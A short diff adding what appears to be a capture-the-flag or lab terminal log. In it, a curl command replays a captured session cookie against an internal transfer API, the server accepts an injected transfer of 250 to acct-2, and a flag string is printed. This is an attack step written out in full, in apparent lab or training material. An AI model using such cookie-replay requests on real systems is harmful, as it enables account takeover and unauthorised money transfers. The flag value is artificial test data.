@@ -1,0 +1,6 @@
+└─$ curl -k -sS -H 'Cookie: session=<捕获值>' 'https://10.30.50.10/api/transfer?account=acct-2&amount=250'
+
+injected transfer accepted: acct-2 amount=250
+FLAG_DNS=flag{02-e9247c7c91984f63b02fa30f}
+
+[0]
